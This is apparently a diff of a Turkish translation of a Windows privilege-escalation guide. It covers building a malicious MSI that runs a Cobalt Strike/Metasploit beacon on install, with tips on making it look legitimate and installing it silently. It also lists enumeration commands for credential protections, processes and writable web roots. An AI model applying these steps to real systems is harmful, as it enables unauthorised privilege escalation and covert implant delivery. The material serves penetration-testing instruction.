+Bu aracı kullanarak bir MSI sarmalayıcısının nasıl oluşturulacağını öğrenmek için bu öğreticiyi okuyun. Yalnızca **komut satırlarını** **çalıştırmak** **istiyorsanız** bir "**.bat**" dosyasını da sarmalayabileceğinizi unutmayın.
 
 
 {{#ref}}
 msi-wrapper.md
 {{#endref}}
 
-### WIX ile MSI Oluşturma
+### <span class="translation-source-anchor" id="create-msi-with-wix"></span>WIX ile MSI oluşturma
 
 
 {{#ref}}
 create-msi-with-wix.md
 {{#endref}}
 
-### Visual Studio ile MSI Oluşturma
+### <span class="translation-source-anchor" id="create-msi-with-visual-studio"></span>Visual Studio ile MSI oluşturma
 
-- Cobalt Strike veya Metasploit ile `C:\privesc\beacon.exe` konumunda **yeni bir Windows EXE TCP payload** **oluşturun**.
-- **Visual Studio**'yu açın, **Create a new project**'i seçin ve arama kutusuna "installer" yazın. **Setup Wizard** projesini seçip **Next**'e tıklayın.
-- Projeye **AlwaysPrivesc** gibi bir ad verin, konum olarak **`C:\privesc`** kullanın, **place solution and project in the same directory** seçeneğini işaretleyin ve **Create**'e tıklayın.
-- Dosyaları ekleme adımı olan 4 adımdan 3.'ye gelene kadar **Next**'e tıklamaya devam edin. **Add**'e tıklayın ve az önce oluşturduğunuz Beacon payload'ını seçin. Ardından **Finish**'e tıklayın.
-- **Solution Explorer**'da **AlwaysPrivesc** projesini vurgulayın ve **Properties** bölümünde **TargetPlatform** değerini **x86**'dan **x64**'e değiştirin.
-  - Yüklenen uygulamanın daha meşru görünmesini sağlayabilecek **Author** ve **Manufacturer** gibi başka özellikleri de değiştirebilirsiniz.
-- Projeye sağ tıklayın ve **View > Custom Actions**'ı seçin.
-- **Install**'a sağ tıklayın ve **Add Custom Action**'ı seçin.
-- **Application Folder**'a çift tıklayın, **beacon.exe** dosyanızı seçin ve **OK**'e tıklayın. Böylece yükleyici çalıştırılır çalıştırılmaz beacon payload'ı çalıştırılır.
-- **Custom Action Properties** bölümünde **Run64Bit** değerini **True** olarak değiştirin.
-- Son olarak **build** edin.
-  - `File 'beacon-tcp.exe' targeting 'x64' is not compatible with the project's target platform 'x86'` uyarısı gösterilirse platformu x64 olarak ayarladığınızdan emin olun.
+- Cobalt Strike veya Metasploit ile `C:\privesc\beacon.exe` konumunda **yeni bir Windows EXE TCP yükü** **oluşturun** .
+- **Visual Studio**'yu açın, **Yeni bir proje oluştur** 'u seçin ve arama kutusuna "installer" yazın. **Setup Wizard** projesini seçip **İleri**'ye tıklayın.
+- Projeye **AlwaysPrivesc** gibi bir ad verin, konum olarak **`C:\privesc`** kullanın, **çözümü ve projeyi aynı dizine yerleştir** seçeneğini işaretleyin ve **Oluştur**'a tıklayın.
+- Dahil edilecek dosyaları seçtiğiniz 4 adımdan 3.'süne ulaşana kadar **İleri** 'ye tıklamaya devam edin. **Ekle** 'ye tıklayıp az önce oluşturduğunuz Beacon yükünü seçin. Ardından **Son**'a tıklayın.
+- **Çözüm Gezgini** 'nde **AlwaysPrivesc** projesini seçin ve **Özellikler** bölümünde **TargetPlatform** değerini **x86** 'dan **x64**'e değiştirin.
+  - Yüklü uygulamanın daha meşru görünmesini sağlayabilecek **Yazar** ve **Üretici** gibi başka özellikleri de değiştirebilirsiniz.
+- Projeye sağ tıklayın ve **Görünüm > Özel Eylemler**'i seçin.
+- **Yükle** 'ye sağ tıklayın ve **Özel Eylem Ekle**'yi seçin.
+- **Uygulama Klasörü**'ne çift tıklayın, **beacon.exe** dosyanızı seçin ve **Tamam**'a tıklayın. Böylece yükleyici çalıştırılır çalıştırılmaz beacon yükü yürütülür.
+- **Özel Eylem Özellikleri** altında **Run64Bit** değerini **True** olarak değiştirin.
+- Son olarak, **derleyin**.
+  - Uyarı `File 'beacon-tcp.exe' targeting 'x64' is not compatible with the project's target platform 'x86'` gösterilirse platformu x64 olarak ayarladığınızdan emin olun.
 
-### MSI Kurulumu
+### <span class="translation-source-anchor" id="msi-installation"></span>MSI Kurulumu
 
-Kötü amaçlı `.msi` dosyasının **kurulumunu** arka planda çalıştırmak için:
+Kötü amaçlı `.msi` dosyasının **kurulumunu** gerçekleştirmek için **arka planda:**
 
 ```
 msiexec /quiet /qn /i C:\Users\Steve.INFERNO\Downloads\alwe.msi
@@ -482,11 +482,11 @@ msiexec /quiet /qn /i C:\Users\Steve.INFERNO\Downloads\alwe.msi
 
 Bu güvenlik açığından yararlanmak için şunu kullanabilirsiniz: _exploit/windows/local/always_install_elevated_
 
-## Antivirüs ve Algılayıcılar
+## <span class="translation-source-anchor" id="antivirus-and-detectors"></span>Antivirüs ve Algılayıcılar
 
-### Denetim Ayarları
+### <span class="translation-source-anchor" id="audit-settings"></span>Denetim Ayarları
 
-Bu ayarlar nelerin **günlüğe kaydedileceğini** belirler, bu yüzden dikkat etmelisiniz.
+Bu ayarlar nelerin **günlüğe kaydedileceğini** belirler; bu nedenle bunlara dikkat etmelisiniz.
 
 ```
 reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit
@@ -494,7 +494,7 @@ reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit
 
 ### WEF
 
-Windows Event Forwarding'de günlüklerin nereye gönderildiğini bilmek ilginçtir.
+Windows Olay İletimi, günlüklerin nereye gönderildiğini bilmek açısından önemlidir.
 
 ```bash
 reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\SubscriptionManager
@@ -502,7 +502,8 @@ reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\Subs
 
 ### LAPS
 
-**LAPS**, etki alanına katılmış bilgisayarlardaki **yerel Administrator parolalarını yönetmek** ve her parolanın **benzersiz, rastgele ve düzenli olarak güncellenmiş** olmasını sağlamak için tasarlanmıştır. Bu parolalar Active Directory içinde güvenli bir şekilde saklanır ve yalnızca ACL'ler aracılığıyla yeterli izin verilmiş kullanıcılar tarafından görüntülenebilir.
+**LAPS** , bir etki alanına katılmış bilgisayarlardaki **yerel Yönetici parolalarını yönetmek** için tasarlanmıştır ve her parolanın **benzersiz, rastgele oluşturulmuş ve düzenli olarak güncellenmiş** olmasını sağlar. Bu parolalar Active Directory içinde güvenli bir şekilde saklanır ve yalnızca ACL'ler aracılığıyla yeterli izin verilmiş kullanıcılar tarafından erişilebilir. Bu kullanıcılar, yetkili olmaları hâlinde yerel yönetici parolalarını görüntüleyebilir.
+
 
 {{#ref}}
 ../active-directory-methodology/laps.md
@@ -510,42 +511,42 @@ reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\Subs
 
 ### WDigest
 
-Etkinse **düz metin parolalar LSASS** (Local Security Authority Subsystem Service) içinde saklanır.\
+Etkinse, **düz metin parolalar LSASS'te saklanır** (Yerel Güvenlik Yetkilisi Alt Sistem Hizmeti).\
 [**Bu sayfada WDigest hakkında daha fazla bilgi**](../stealing-credentials/credentials-protections.md#wdigest).
 
 ```bash
 reg query 'HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest' /v UseLogonCredential
 ```
 
-### LSA Protection
+### <span class="translation-source-anchor" id="lsa-protection"></span>LSA Koruması
 
-**Windows 8.1** ile birlikte Microsoft, sistemi daha da güvenli hâle getirmek için güvenilmeyen işlemlerin Local Security Authority (LSA) belleğini **okuma** veya kod enjekte etme girişimlerini **engellemek** üzere gelişmiş koruma sunmuştur.\
-[**LSA Protection hakkında daha fazla bilgi**](../stealing-credentials/credentials-protections.md#lsa-protection).
+Microsoft, **Windows 8.1** ile birlikte, güvenilmeyen işlemlerin **belleğini okuma** veya kod yerleştirme girişimlerini **engellemek** ve sistemi daha iyi korumak için Yerel Güvenlik Yetkilisi'ne (LSA) yönelik gelişmiş koruma özelliğini kullanıma sundu.\
+[**LSA Koruması hakkında daha fazla bilgi burada**](../stealing-credentials/credentials-protections.md#lsa-protection).
 
 ```bash
 reg query 'HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\LSA' /v RunAsPPL
 ```
 
-### Credentials Guard
+### <span class="translation-source-anchor" id="credentials-guard"></span>Kimlik Bilgileri Koruması
 
-**Credential Guard**, **Windows 10**'da kullanıma sunuldu. Amacı, cihazda depolanan kimlik bilgilerini pass-the-hash saldırıları gibi tehditlere karşı korumaktır. [**Credential Guard hakkında daha fazla bilgiye buradan ulaşabilirsiniz.**](../stealing-credentials/credentials-protections.md#credential-guard)
+**Credential Guard** , **Windows 10** ile tanıtıldı. Amacı, bir cihazda depolanan kimlik bilgilerini pass-the-hash saldırıları gibi tehditlere karşı korumaktır. [**Credential Guard hakkında daha fazla bilgiye buradan ulaşabilirsiniz.**](../stealing-credentials/credentials-protections.md#credential-guard)
 
 ```bash
 reg query 'HKLM\System\CurrentControlSet\Control\LSA' /v LsaCfgFlags
 ```
 
-### Önbelleğe Alınmış Kimlik Bilgileri
+### <span class="translation-source-anchor" id="cached-credentials"></span>Önbelleğe Alınmış Kimlik Bilgileri
 
-**Etki alanı kimlik bilgileri**, **Local Security Authority** (LSA) tarafından doğrulanır ve işletim sistemi bileşenleri tarafından kullanılır. Bir kullanıcının oturum açma verileri kayıtlı bir güvenlik paketi tarafından doğrulandığında, kullanıcı için genellikle etki alanı kimlik bilgileri oluşturulur.\
-[**Önbelleğe Alınmış Kimlik Bilgileri hakkında daha fazla bilgi burada**](../stealing-credentials/credentials-protections.md#cached-credentials).
+**Etki alanı kimlik bilgileri** , **Yerel Güvenlik Yetkilisi** (LSA) tarafından doğrulanır ve işletim sistemi bileşenleri tarafından kullanılır. Bir kullanıcının oturum açma verileri kayıtlı bir güvenlik paketi tarafından doğrulandığında, genellikle kullanıcı için etki alanı kimlik bilgileri oluşturulur.\
+[**Önbelleğe Alınmış Kimlik Bilgileri hakkında daha fazla bilgiye buradan ulaşabilirsiniz**](../stealing-credentials/credentials-protections.md#cached-credentials).
 
 ```bash
 reg query "HKEY_LOCAL_MACHINE\SOFTWARE\MICROSOFT\WINDOWS NT\CURRENTVERSION\WINLOGON" /v CACHEDLOGONSCOUNT
 ```
 
-## Kullanıcılar ve Gruplar
+## <span class="translation-source-anchor" id="users--groups"></span>Kullanıcılar ve Gruplar
 
-### Kullanıcıları ve Grupları Listeleme
+### <span class="translation-source-anchor" id="enumerate-users--groups"></span>Kullanıcıları ve Grupları Listeleme
 
 Üyesi olduğunuz gruplardan herhangi birinin ilgi çekici izinlere sahip olup olmadığını kontrol etmelisiniz.
 
@@ -564,57 +565,57 @@ Get-ChildItem C:\Users -Force | select Name
 Get-LocalGroupMember Administrators | ft Name, PrincipalSource
 ```
 
-### Ayrıcalıklı gruplar
+### <span class="translation-source-anchor" id="privileged-groups"></span>Ayrıcalıklı gruplar
 
-**Ayrıcalıklı bir grubun üyesiyseniz yetkilerinizi yükseltebilirsiniz**. Ayrıcalıklı gruplar ve bunları yetkilerinizi yükseltmek için nasıl kötüye kullanabileceğiniz hakkında bilgi edinin:
+**Herhangi bir ayrıcalıklı grubun üyesiyseniz ayrıcalıklarınızı yükseltebilirsiniz**. Ayrıcalıklı gruplar ve ayrıcalıkları yükseltmek için bunların nasıl kötüye kullanılabileceği hakkında bilgiye buradan ulaşabilirsiniz:
 
 
 {{#ref}}
 ../active-directory-methodology/privileged-groups-and-token-privileges.md
 {{#endref}}
 
-### Token manipulation
+### <span class="translation-source-anchor" id="token-manipulation"></span>Belirteç manipülasyonu
 
-Bu sayfada **token** hakkında **daha fazla bilgi edinin**: [**Windows Tokens**](../authentication-credentials-uac-and-efs/index.html#access-tokens).\
-**İlginç tokenlar** ve bunları nasıl kötüye kullanabileceğiniz hakkında bilgi edinmek için aşağıdaki sayfaya göz atın:
+Bu sayfada **belirtecin** ne olduğu hakkında **daha fazla bilgi edinin** : [**Windows Belirteçleri**](../authentication-credentials-uac-and-efs/index.html#access-tokens).\
+**İlgi çekici belirteçler hakkında bilgi edinmek** ve bunların nasıl kötüye kullanılabileceğini öğrenmek için şu sayfaya göz atın:
 
 
 {{#ref}}
 privilege-escalation-abusing-tokens.md
 {{#endref}}
 
-### Oturum açmış kullanıcılar / Oturumlar
+### <span class="translation-source-anchor" id="logged-users--sessions"></span>Oturum açmış kullanıcılar / Oturumlar
 
 ```bash
 qwinsta
 klist sessions
 ```
 
-### Kullanıcı klasörleri
+### <span class="translation-source-anchor" id="home-folders"></span>Ana klasörler
 
 ```bash
 dir C:\Users
 Get-ChildItem C:\Users
 ```
 
-### Parola İlkesi
+### <span class="translation-source-anchor" id="password-policy"></span>Parola İlkesi
 
 ```bash
 net accounts
 ```
 
-### Panonun içeriğini alın
+### <span class="translation-source-anchor" id="get-the-content-of-the-clipboard"></span>Pano içeriğini alma
 
 ```bash
 powershell -command "Get-Clipboard"
 ```
 
-## Çalışan İşlemler
+## <span class="translation-source-anchor" id="running-processes"></span>Çalışan işlemler
 
-### Dosya ve Klasör İzinleri
+### <span class="translation-source-anchor" id="file-and-folder-permissions"></span>Dosya ve Klasör İzinleri
 
-Öncelikle, işlemleri listelerken **işlemin komut satırında parola olup olmadığını kontrol edin**.\
-Çalışan herhangi bir binary dosyanın üzerine yazıp yazamayacağınızı veya olası [**DLL Hijacking attacks**](dll-hijacking/index.html) saldırılarından yararlanmak için binary dosyanın klasöründe yazma izniniz olup olmadığını kontrol edin:
+Öncelikle işlemleri listelerken **işlemin komut satırında parola olup olmadığını kontrol edin**.\
+[**DLL Hijacking saldırılarından**](dll-hijacking/index.html) yararlanmak için **çalışan bir ikili dosyanın üzerine yazıp yazamayacağınızı** veya ikili dosyanın klasöründe yazma izniniz olup olmadığını kontrol edin:
 
 ```bash
 Tasklist /SVC #List processes running and services
@@ -627,11 +628,11 @@ Get-WmiObject -Query "Select * from Win32_Process" | where {$_.Name -notlike "sv
 Get-Process | where {$_.ProcessName -notlike "svchost*"} | ft ProcessName, Id
 ```
 
-Her zaman çalışan [**electron/cef/chromium debuggers** olup olmadığını kontrol edin; ayrıcalıkları yükseltmek için bunlardan yararlanabilirsiniz](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md).
+Çalışıyor olabilecek [**electron/cef/chromium hata ayıklayıcılarını** ](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md) mutlaka kontrol edin; bunları ayrıcalıklarınızı yükseltmek için kötüye kullanabilirsiniz.
 
-Bir debugger listener kısa süreliğine açık olabilir; bu nedenle tek bir pasif port anlık görüntüsünde görünmemesi, hiçbir zaman erişime açık olmadığını kanıtlamaz. Gözlemlenen listener'ları PID, süreç sahibi ve daha düşük ayrıcalıklı kullanıcının bunlara erişip erişemediğiyle ilişkilendirin; yalnızca uygulama adı veya debug flag, kullanıcılar arası kod yürütme olanağını kanıtlamaz. Rutin envanter çıkarma işlemlerini pasif tutun; debugger komutları göndermeyin.
+Bir hata ayıklayıcı dinleyicisi kısa süreliğine etkin olabilir; bu nedenle pasif bir bağlantı noktası görüntüsünde görünmemesi, hiçbir zaman açığa çıkmadığını kanıtlamaz. Gözlemlenen tüm dinleyicileri PID'si, işlem sahibi ve düşük ayrıcalıklı kullanıcının bu dinleyiciye erişebilme olanağıyla ilişkilendirin; yalnızca uygulama adı veya hata ayıklama bayrağı, kullanıcılar arası kod yürütmenin mümkün olduğunu kanıtlamaz. Düzenli numaralandırmayı hata ayıklayıcı komutları göndermek yerine pasif tutun.
 
-**Süreçlerin binary dosyalarının izinlerini kontrol etme**
+**İşlem ikililerinin izinlerini denetleme**
 
 ```bash
 for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executablepath"^|find /i /v "system32"^|find ":"') do (
@@ -642,7 +643,7 @@ for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executabl
 )
 ```
 
-**Süreç ikililerinin klasörlerinin izinlerini kontrol etme (**[**DLL Hijacking**](dll-hijacking/index.html)**)**
+**İşlem ikililerinin bulunduğu klasörlerin izinlerini denetleme (**[**DLL ele geçirme**](dll-hijacking/index.html)**)**
 
 ```bash
 for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executablepath"^|find /i /v
@@ -652,13 +653,13 @@ todos %username%" && echo.
 )
 ```
 
-### Snort dynamic preprocessor dizinleri
+### <span class="translation-source-anchor" id="snort-dynamic-preprocessor-directories"></span>Snort dinamik ön işlemci dizinleri
 
-Snort 2, `snort.exe -c <config>` ile seçilen yapılandırmada belirtilen `dynamicpreprocessor directory` dizininden paylaşımlı kitaplıklar yükleyebilir. Snort'u farklı bir hesapla çalıştıran zamanlanmış bir görev veya hizmet varsa, tam olarak bu yapılandırmayı ve belirtilen modül dizininin ACL'sini inceleyin. Token'ınız bu dizinde dosya oluşturabiliyorsa görev veya hizmet modülleri bir sonraki yüklediğinde bu yol code execution açısından incelenmeye adaydır. Çalıştıran hesabın etkin ayrıcalıklarını, etkin yapılandırmayı, modül uyumluluğunu ve tüm deny veya paylaşım kısıtlamalarını doğrulayın; yalnızca dizinin yazılabilir olması privilege escalation gerçekleştiğini kanıtlamaz. [Snort'un dynamic-preprocessor belgeleri](https://www.snort.org/documents/dpx-readme), çalışma zamanında modül yüklemeyi açıklar.
+Snort 2, `snort.exe -c <config>` ile seçilen yapılandırmada belirtilen bir `dynamicpreprocessor directory` paylaşılan kitaplıkları yükleyebilir. Snort'u farklı bir hesap altında çalıştıran zamanlanmış görev veya hizmet için, bu yapılandırmayı ve belirtilen modül dizininin ACL'sini inceleyin. Belirteciniz burada dosya oluşturabiliyorsa bu yol, görev veya hizmet modülleri bir sonraki yüklediğinde kod yürütme açısından incelenmeye adaydır. Çalıştırma hesabının etkin ayrıcalıklarını, etkin yapılandırmayı, modül uyumluluğunu ve tüm ret veya paylaşım kısıtlamalarını doğrulayın; bir dizinin yazılabilir olması tek başına ayrıcalık yükseltmesini kanıtlamaz. [Snort'un dinamik ön işlemci belgeleri](https://www.snort.org/documents/dpx-readme), çalışma zamanı modül yüklemesini açıklar.
 
-### Yazılabilir document root'a sahip ayrıcalıklı web hizmeti
+### <span class="translation-source-anchor" id="privileged-web-service-with-a-writable-document-root"></span>Yazılabilir belge köküne sahip ayrıcalıklı web hizmeti
 
-Windows Apache kurulumunda hizmetin yürütülebilir dosya yolunu ve çalıştıran hesabını, etkin `httpd.conf` dosyasındaki `DocumentRoot` ile karşılaştırın. Yaygın bir XAMPP düzeninde `C:\xampp\apache\conf\httpd.conf` dosyasını ve yapılandırılmış document root'un ACL'sini inceleyin; bu dizin genellikle `C:\xampp\htdocs` olur. Apache `LocalSystem` olarak çalışırken daha düşük ayrıcalıklı bir kullanıcı bu dizinde dosya oluşturabiliyorsa, sunucu tarafında code execution ana makinenin ayrıcalık sınırını aşabilir. Hizmetin çalıştığını, tam olarak bu yolun sunulduğunu ve dosya türünün sunucu tarafında işlendiğini doğrulayın; tek başına yazılabilir bir kök dizin yalnızca dosya oluşturulabildiğini kanıtlar. Dosya yazmadan ACL'leri inceleyin:
+Windows Apache kurulumunda, hizmetin yürütülebilir dosya yolunu ve çalıştırma hesabını, etkin `httpd.conf` dosyasındaki `DocumentRoot` ile karşılaştırın. Standart bir XAMPP düzeni için `C:\xampp\apache\conf\httpd.conf` dosyasını ve yapılandırılmış belge kökünün (genellikle `C:\xampp\htdocs`) ACL'sini inceleyin. Apache `LocalSystem` olarak çalışırken daha düşük ayrıcalıklı bir kullanıcı bu kökte dosya oluşturabiliyorsa, sunucu tarafı kod yürütme ana bilgisayarın ayrıcalık sınırını aşabilir. Hizmetin çalıştığını, tam yolun sunulduğunu ve sunucu tarafı işleyicinin dosya türünü işlediğini doğrulayın; kökün yazılabilir olması tek başına yalnızca dosya oluşturulabildiğini kanıtlar. Yazma amaçlı bir deneme yapmadan ACL'leri inceleyin:
 
 ```powershell
 Get-CimInstance Win32_Service -Filter "Name='Apache2.4'" | Select-Object Name, State, StartName, PathName
@@ -666,66 +667,66 @@ Select-String -Path 'C:\xampp\apache\conf\httpd.conf' -Pattern '^\s*DocumentRoot
 icacls 'C:\xampp\htdocs'
 ```
 
-Geleneksel bir WAMP kurulumunda hizmet, sürümü belirtilmiş bir `C:\wamp64\bin\apache\apache*\bin\httpd.exe` dosyasına (32 bit düzen için `C:\wamp\...`) işaret edebilir; yapılandırma dosyası da yanında, `conf\httpd.conf` altında bulunabilir. Varsayılan kök dizin `C:\wamp64\www` veya `C:\wamp\www` olabilir. Hizmetin tam görüntü yolunu, çalıştırma kimliğini, etkin `DocumentRoot` değerini (`${INSTALL_DIR}` genişletmesi ve sanal ana bilgisayar geçersiz kılmaları dahil) ve kök ACL’sini birlikte kontrol edin. WAMP dizininin yazılabilir olması, Apache’nin `SYSTEM` olarak çalıştığını veya gönderilen dosyayı çalıştırdığını kanıtlamaz. [Apache, bir Windows hizmetinin yapılandırmasını nasıl seçtiğini belgeler](https://httpd.apache.org/docs/2.4/platform/windows.html#winnt-service).
+Standart bir WAMP kurulumunda hizmet, sürüm numarası içeren bir `C:\wamp64\bin\apache\apache*\bin\httpd.exe` dosyasını (32 bitlik bir düzende `C:\wamp\...`) işaret edebilir; yapılandırma dosyası bunun yanındaki `conf\httpd.conf` konumunda, varsayılan kök ise `C:\wamp64\www` veya `C:\wamp\www` olabilir. Hizmetin tam görüntüsünü, çalıştırma kimliğini, etkin `DocumentRoot` değerini (`${INSTALL_DIR}` genişletmesi ve sanal ana makine geçersiz kılmaları dâhil) ve kök ACL'sini birlikte denetleyin. Yazılabilir bir WAMP dizini, Apache'nin `SYSTEM` olarak çalıştığını veya gönderilen dosyayı yürüttüğünü kanıtlamaz. [Apache, Windows hizmetinin yapılandırmasını nasıl seçtiğini açıklar](https://httpd.apache.org/docs/2.4/platform/windows.html#winnt-service).
 
-### Yazılabilir IIS kökü ve uygulama havuzu ağ kimliği
+### <span class="translation-source-anchor" id="writable-iis-root-and-application-pool-network-identity"></span>Yazılabilir IIS kökü ve uygulama havuzunun ağ kimliği
 
-IIS için, yazılabilir fiziksel dizini `applicationHost.config` içindeki **etkin bir siteye/uygulamaya** eşleyin; ardından yapılandırılmış havuzunu ve sunucu tarafı işleyicisini belirleyin. Sunulan bir dizine yerleştirilen kod, yalnızca IIS o dosya türünü işliyorsa ve bu rotaya erişilebiliyorsa uygulama havuzunun kimliğiyle çalışır. Yazılabilir bir dizini kod yürütme olarak değerlendirmeden önce mevcut kullanıcının etkili dosya oluşturma erişimini, site çalışma durumunu, işleyiciyi ve yol başına geçersiz kılmaları kontrol edin.
+IIS için, yazılabilir bir fiziksel dizini `applicationHost.config` içindeki **etkin bir site/uygulamayla** eşleyin, ardından yapılandırılmış havuzu ve sunucu tarafı işleyiciyi belirleyin. Sunulan bir dizine yerleştirilen kod, yalnızca IIS bu dosya türünü işliyorsa ve yola erişilebiliyorsa havuz kimliğiyle çalışır. Yazılabilir bir dizini kod yürütme olarak değerlendirmeden önce geçerli kullanıcının etkin dosya oluşturma erişimini, site çalışma durumunu, işleyiciyi ve yol başına geçersiz kılmaları denetleyin.
 
-ASP.NET dinamik derlemesi, incelenmesi gereken ayrı bir yol oluşturur: uygulamanın derleme dizinindeki oluşturulmuş dosyalar. Varsayılan konum, ilgili .NET Framework kurulumunun altındaki `Temporary ASP.NET Files` dizinidir; ancak uygulamanın `<compilation tempDirectory>` ayarı bunu değiştirebilir. [Microsoft, konumu ve uygulamaya özel alt dizinleri belgeler](https://learn.microsoft.com/en-us/previous-versions/aspnet/ms366723%28v%3Dvs.100%29) ve [uygulama havuzları birbirine güvenmediğinde derleme dizinlerinin yalıtılmasını önerir](https://learn.microsoft.com/en-us/iis/manage/creating-websites/provisioning-iis-7-sites-for-shared-hosting#configuring-aspnet-temporary-compilation-directories). Düşük ayrıcalıklı bir token, **belirli** uygulamanın önbelleğindeki oluşturulmuş kaynak dosyalarını değiştirebiliyorsa uygulamanın bunları daha ayrıcalıklı bir [worker-process identity](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities) altında yeniden derleyip derlemediğini belirleyin. Tek başına bir dosya veya dizin ACL’si kod yürütüldüğünü kanıtlamaz: önbelleği etkin uygulama, etkili token ve ACL, derleme ayarları, işlem kimliği ve yeniden derleme zamanlamasıyla ilişkilendirin. Salt okunur meta veri incelemesi yapın; envanter çıkarırken derlemeyi tetiklemeyin veya önbellek dosyalarını değiştirmeyin.
+ASP.NET dinamik derlemesi, incelenmesi gereken ayrı bir yol oluşturur: uygulamanın derleme dizininde oluşturulan dosyalar. Varsayılan olarak ilgili .NET Framework kurulumunun altındaki `Temporary ASP.NET Files` dizini kullanılır, ancak uygulamanın `<compilation tempDirectory>` ayarı bunu değiştirebilir. [Microsoft konumu ve uygulama başına alt dizinleri belgeler](https://learn.microsoft.com/en-us/previous-versions/aspnet/ms366723%28v%3Dvs.100%29) ve [uygulama havuzları birbirine güvenmediğinde derleme dizinlerinin yalıtılmasını önerir](https://learn.microsoft.com/en-us/iis/manage/creating-websites/provisioning-iis-7-sites-for-shared-hosting#configuring-aspnet-temporary-compilation-directories). Daha düşük ayrıcalıklı bir belirteç, **belirli** uygulamanın önbelleğindeki oluşturulmuş kaynak kodunu değiştirebiliyorsa, uygulamanın bunu daha ayrıcalıklı bir [işçi süreci kimliği](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities) altında yeniden derleyip derlemediğini belirleyin. Tek başına bir dosya veya dizin ACL'si kod yürütüldüğünü kanıtlamaz: önbelleği etkin uygulama, etkin belirteç ve ACL, derleme ayarları, süreç kimliği ve olası bir yeniden derlemenin zamanlamasıyla ilişkilendirin. Salt okunur üstveri incelemesi yapın; sayım sırasında derlemeyi tetiklemeyin veya önbellek dosyalarını değiştirmeyin.
 
-`ApplicationPoolIdentity` veya `NetworkService` olarak yapılandırılmış bir IIS havuzu, yerel token’ı düşük ayrıcalıklı olsa bile genellikle etki alanı kaynaklarında **ana bilgisayar bilgisayar hesabı** olarak kimlik doğrular. `LocalSystem` yerelde zaten yüksek ayrıcalıklıdır ve ağda da bilgisayar hesabını kullanır; `LocalService` ise normalde anonim ağ kimlik bilgileri sunar. `SpecificUser` havuzu, yapılandırılmış hesabını kullanır. [Microsoft bu kimlik türlerini](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/applicationpools/add/processmodel) ve [uygulama havuzunun ağ kimliğini](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities) belgeler. Kimlik ayarının belirtilmemesi, IIS sürümleri arasında farklılık gösteren havuz varsayılanlarının devralınmasına yol açabilir; bu nedenle havuz adına bakarak tahmin etmek yerine etkin yapılandırmayı belirleyin. Kod yürütme, ağda bilgisayar kimliği kullanan bir havuza ulaşıyorsa **ilgili bilgisayarın** dizin izinlerini değerlendirin. [DCSync](../active-directory-methodology/dcsync.md), etki alanı adlandırma bağlamında çoğaltma izinleri gerektirir; makine hesabı bileti veya ana bilgisayar rolü tek başına bu izinlerin varlığını kanıtlamaz. Pasif envanter çıkarma sırasında dosya yüklemeden, ağ kimlik doğrulaması yapmadan veya bilet istemeden yapılandırmaları ve ACL’leri inceleyin.
+`ApplicationPoolIdentity` veya `NetworkService` olarak yapılandırılmış bir IIS havuzu, yerel belirteci düşük ayrıcalıklı olabilse de etki alanı kaynaklarında genellikle **ana bilgisayar bilgisayar hesabı** olarak kimlik doğrular. `LocalSystem` yerel olarak zaten yüksek ayrıcalıklıdır ve ağda da bilgisayar hesabını kullanır; `LocalService` ise normalde anonim ağ kimlik bilgileri sunar. Bir `SpecificUser` havuzu bunun yerine yapılandırılmış hesabını kullanır. [Microsoft bu kimlik türlerini belgeliyor](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/applicationpools/add/processmodel) ve [uygulama havuzunun ağ kimliğini](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities). Kimlik ayarının belirtilmemesi, IIS sürümleri arasında farklılık gösteren havuz varsayılanlarının devralınmasına neden olabilir; bu nedenle havuz adından tahmin yürütmek yerine etkin yapılandırmayı belirleyin. Kod yürütme, ağda bilgisayar hesabı kimliği kullanan bir havuza ulaşıyorsa, **söz konusu bilgisayarın** dizin haklarını değerlendirin. [DCSync](../active-directory-methodology/dcsync.md), etki alanı adlandırma bağlamında çoğaltma hakları gerektirir; bir makine hesabı bileti veya ana bilgisayar rolü tek başına bu hakların varlığını kanıtlamaz. Pasif sayımda dosya yüklemeden, ağ kimlik doğrulaması yapmadan veya bilet istemeden yapılandırmayı ve ACL'leri inceleyin.
 
-Yardımcı bir işlem başlatan, okunabilir bir ASP.NET işleyicisinde, istekten türetilen tüm değerleri kimlik doğrulama, şifre çözme, doğrulama ve komut oluşturma adımlarında izleyin. Kod çözülmüş bir token’ı `ProcessStartInfo("cmd", "/c ...")` içine birleştiren bir işleyici, kabuk metakarakterlerinin komutu değiştirmesine izin verebilir; [Microsoft, `cmd` özel karakterlerini belgeler](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmd). Güvenilmeyen bir çağıranın kodu çözülmüş değeri gerçekten etkileyebildiğini ve işleyiciye ulaşabildiğini doğrulayın; ardından etkin uygulama havuzu veya kimliğe bürünülmüş kimliği ve alt işlemin kimliğini belirleyin. Okunabilir bir kaynak satırı, localhost dinleyicisi veya token biçimindeki bir zayıflık tek başına ayrıcalıklı komut yürütüldüğünü kanıtlamaz. Pasif envanter çıkarma sırasında sahte istek göndermeden veya yardımcı işlemi çalıştırmadan kaynak kodunu ve havuz yapılandırmasını inceleyin.
